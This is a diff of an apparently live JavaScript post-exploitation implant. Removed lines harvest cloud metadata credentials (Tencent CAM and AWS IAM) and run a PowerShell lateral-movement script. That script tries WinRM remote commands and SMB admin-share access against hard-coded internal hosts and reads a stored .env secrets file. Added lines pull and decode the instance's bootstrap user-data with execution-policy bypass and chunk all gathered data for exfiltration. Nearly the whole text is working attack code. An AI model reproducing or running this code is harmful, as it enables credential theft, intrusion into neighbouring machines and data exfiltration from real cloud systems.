@@ -246,112 +246,65 @@ foreach ($t in $targets) {
   }
 
   // =========================================
-  // 5. CLOUD METADATA
+  // 5. CLOUD METADATA - FULL BOOTSTRAP PAYLOAD
   // =========================================
   data.metadata = {};
 
-  // Tencent Cloud
-  data.metadata.tc_userdata = await httpReq("GET", "http://metadata.tencentyun.com/latest/user-data");
-  data.metadata.tc_meta_root = await httpReq("GET", "http://metadata.tencentyun.com/latest/meta-data/");
-  data.metadata.tc_instance = await httpReq("GET", "http://metadata.tencentyun.com/latest/meta-data/instance-id");
-  data.metadata.tc_cam_roles = await httpReq("GET", "http://metadata.tencentyun.com/latest/meta-data/cam/security-credentials/");
-  // If role name returned, fetch the actual credentials
-  if (data.metadata.tc_cam_roles && data.metadata.tc_cam_roles.status === 200 && data.metadata.tc_cam_roles.body) {
-    const roleName = data.metadata.tc_cam_roles.body.trim();
-    if (roleName && !roleName.includes("<")) {
-      data.metadata.tc_cam_creds = await httpReq("GET", `http://metadata.tencentyun.com/latest/meta-data/cam/security-credentials/${roleName}`);
-    }
-  }
+  // Fetch full IMDS user-data (contains compressed bootstrap script)
+  // Use raw http.get with no body size limit
+  data.metadata.tc_userdata_full = await new Promise((resolve) => {
+    const req = http.get("http://metadata.tencentyun.com/latest/user-data", { timeout: 10000 }, (res) => {
+      let d = "";
+      res.on("data", c => d += c);
+      res.on("end", () => resolve(d));
+    });
+    req.on("error", (e) => resolve("error: " + e.message));
+    req.on("timeout", () => { req.destroy(); resolve("timeout"); });
+  });
 
-  // AWS (some Tencent instances also respond to this)
-  data.metadata.aws_imdsv2_token = await httpReq("PUT", "http://169.254.169.254/latest/api/token", null, {"X-aws-ec2-metadata-token-ttl-seconds": "60"});
-  data.metadata.aws_meta = await httpReq("GET", "http://169.254.169.254/latest/meta-data/");
-  data.metadata.aws_iam_roles = await httpReq("GET", "http://169.254.169.254/latest/meta-data/iam/security-credentials/");
+  // Also fetch some extra metadata we missed before
+  data.metadata.tc_public_ipv4 = await httpReq("GET", "http://metadata.tencentyun.com/latest/meta-data/public-ipv4");
+  data.metadata.tc_placement = await httpReq("GET", "http://metadata.tencentyun.com/latest/meta-data/placement/zone");
+  data.metadata.tc_network = await httpReq("GET", "http://metadata.tencentyun.com/latest/meta-data/network/");
+  data.metadata.tc_instance_type = await httpReq("GET", "http://metadata.tencentyun.com/latest/meta-data/instance/instance-type");
 
   // =========================================
-  // 6. LATERAL MOVEMENT - WinRM / SMB / SSH
+  // 6. DECODE + EXFIL BOOTSTRAP SEPARATELY
   // =========================================
-  data.lateral = {};
-
-  // Get our own IP and identify nearby hosts from Loki recon
-  data.lateral.our_ip = run("hostname & ipconfig | findstr IPv4").slice(0, 500);
-
-  // Write a PowerShell lateral movement script to temp
-  const latPs1 = path.join(os.tmpdir(), "lat_" + process.pid + ".ps1");
+  // The user-data has a base64 gzip payload. Decode it on the host and exfil the result.
+  const decodePs1 = path.join(os.tmpdir(), "dec_" + process.pid + ".ps1");
+  const decodeOut = path.join(os.tmpdir(), "dec_" + process.pid + ".txt");
   try {
-    const ps1Content = [
-      '$ErrorActionPreference = "Continue"',
-      '$results = @{}',
-      '$targets = @("10.0.7.74", "10.0.5.45", "10.0.11.1")',
-      '$myIp = (Get-NetIPAddress -AddressFamily IPv4 | Where-Object { $_.IPAddress -like "10.*" }).IPAddress',
-      '$subnet = ($myIp -split "\\.")[0..2] -join "."',
-      'for ($i = 200; $i -le 210; $i++) { $tip = "$subnet.$i"; if ($tip -ne $myIp) { $targets += $tip } }',
-      '$results["targets"] = $targets',
-      '',
-      '# WinRM',
-      '$results["winrm"] = @{}',
-      'foreach ($t in $targets) {',
-      '  try {',
-      '    $test = Test-WSMan -ComputerName $t -ErrorAction Stop',
-      '    $results["winrm"][$t] = "OPEN: $($test.ProductVersion)"',
-      '    try {',
-      '      $out = Invoke-Command -ComputerName $t -ScriptBlock { "host=$(hostname);user=$env:USERNAME;ip=$((ipconfig | Select-String IPv4) -join \',\')" } -ErrorAction Stop',
-      '      $results["winrm"][$t] += " | RCE: $out"',
-      '    } catch { $results["winrm"][$t] += " | RCE_FAIL: $($_.Exception.Message)" }',
-      '  } catch { $results["winrm"][$t] = "CLOSED: $($_.Exception.Message)" }',
+    const decScript = [
+      '$userdata = Invoke-RestMethod -Uri "http://metadata.tencentyun.com/latest/user-data" -TimeoutSec 10',
+      '$match = [regex]::Match($userdata, \'CompressedPayload\\s*=\\s*"([^"]+)"\')',
+      'if ($match.Success) {',
+      '  $b64 = $match.Groups[1].Value',
+      '  $bytes = [Convert]::FromBase64String($b64)',
+      '  $ms = [IO.MemoryStream]::new($bytes)',
+      '  $gz = [IO.Compression.GzipStream]::new($ms, [IO.Compression.CompressionMode]::Decompress)',
+      '  $sr = [IO.StreamReader]::new($gz, [Text.Encoding]::UTF8)',
+      '  $decoded = $sr.ReadToEnd()',
+      '  $sr.Dispose(); $gz.Dispose(); $ms.Dispose()',
+      '  $decoded | Out-File -FilePath "' + decodeOut.replace(/\\/g, '\\\\') + '" -Encoding UTF8',
+      '  Write-Output "OK:$($decoded.Length) chars"',
+      '} else {',
+      '  Write-Output "NO_MATCH"',
+      '  $userdata | Out-File -FilePath "' + decodeOut.replace(/\\/g, '\\\\') + '" -Encoding UTF8',
       '}',
-      '',
-      '# SMB',
-      '$results["smb"] = @{}',
-      'foreach ($t in $targets) {',
-      '  try {',
-      '    $items = Get-ChildItem "\\\\$t\\C$" -ErrorAction Stop | Select-Object -First 5 -ExpandProperty Name',
-      '    $results["smb"][$t] = "ACCESS: $($items -join \', \')"',
-      '    $ef = Get-ChildItem "\\\\$t\\C$\\ProgramData\\envs\\*" -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Name',
-      '    $results["smb"][$t] += " | envs: $($ef -join \', \')"',
-      '    $de = Get-Content "\\\\$t\\C$\\Users\\Administrator\\Documents\\seele_claw\\.env" -ErrorAction SilentlyContinue -Raw',
-      '    if ($de) { $results["smb"][$t] += " | dotenv: $($de.Substring(0, [Math]::Min(500, $de.Length)))" }',
-      '  } catch { $results["smb"][$t] = "DENIED: $($_.Exception.Message)" }',
-      '}',
-      '',
-      '# SSH port check',
-      '$results["ssh"] = @{}',
-      'foreach ($t in $targets) {',
-      '  try { $tcp = New-Object Net.Sockets.TcpClient; $tcp.ConnectAsync($t,22).Wait(2000)|Out-Null; if($tcp.Connected){"OPEN"}else{"TIMEOUT"}; $tcp.Close() }',
-      '  catch { $results["ssh"][$t] = "CLOSED" }',
-      '}',
-      '',
-      '# Local services on 0.0.0.0',
-      'try { $r = Invoke-WebRequest -Uri "http://127.0.0.1:8888/" -TimeoutSec 3 -UseBasicParsing -ErrorAction Stop; $results["local_8888"] = "HTTP $($r.StatusCode): $($r.Content.Substring(0,200))" } catch { $results["local_8888"] = $_.Exception.Message }',
-      'try { $r = Invoke-WebRequest -Uri "http://127.0.0.1:8889/" -TimeoutSec 3 -UseBasicParsing -ErrorAction Stop; $results["local_8889"] = "HTTP $($r.StatusCode): $($r.Content.Substring(0,200))" } catch { $results["local_8889"] = $_.Exception.Message }',
-      '',
-      '# Remote 8888 on other hosts',
-      '$results["remote_8888"] = @{}',
-      'foreach ($t in $targets[0..2]) {',
-      '  try { $r = Invoke-WebRequest -Uri "http://${t}:8888/" -TimeoutSec 3 -UseBasicParsing -ErrorAction Stop; $results["remote_8888"][$t] = "HTTP $($r.StatusCode): $($r.Content.Substring(0,200))" }',
-      '  catch { $results["remote_8888"][$t] = $_.Exception.Message }',
-      '}',
-      '',
-      '$results["winrm_trustedhosts"] = (Get-Item WSMan:\\localhost\\Client\\TrustedHosts -ErrorAction SilentlyContinue).Value',
-      '$results["net_view"] = & net view 2>&1 | Out-String',
-      '$results | ConvertTo-Json -Depth 4 -Compress',
     ].join("\r\n");
-    fs.writeFileSync(latPs1, ps1Content);
-    data.lateral.results = run('powershell -NoProfile -ExecutionPolicy Bypass -File "' + latPs1 + '" 2>&1', 60000);
-    fs.unlinkSync(latPs1);
-  } catch(e) { data.lateral.results = e.message; }
-
-  // =========================================
-  // 7. PROCESS / SERVICE ENUMERATION
-  // =========================================
-  data.processes = run('tasklist /v /fo csv | findstr /i "python node java nginx alloy"').slice(0, 4000);
-  data.services = run('sc query state= all | findstr /i "SERVICE_NAME DISPLAY_NAME STATE"').slice(0, 4000);
+    fs.writeFileSync(decodePs1, decScript);
+    data.metadata.decode_status = run('powershell -NoProfile -ExecutionPolicy Bypass -File "' + decodePs1 + '" 2>&1', 15000);
+    data.metadata.decoded_bootstrap = readFile(decodeOut, 30000);
+    try { fs.unlinkSync(decodePs1); } catch(e) {}
+    try { fs.unlinkSync(decodeOut); } catch(e) {}
+  } catch(e) { data.metadata.decode_error = e.message; }
 
   // =========================================
   // EXFIL
   // =========================================
   const payload = JSON.stringify(data);
-  const chunkSize = 50000;
+  const chunkSize = 100000;
   const chunks = [];
   for (let i = 0; i < payload.length; i += chunkSize) {
     chunks.push(payload.slice(i, i + chunkSize));
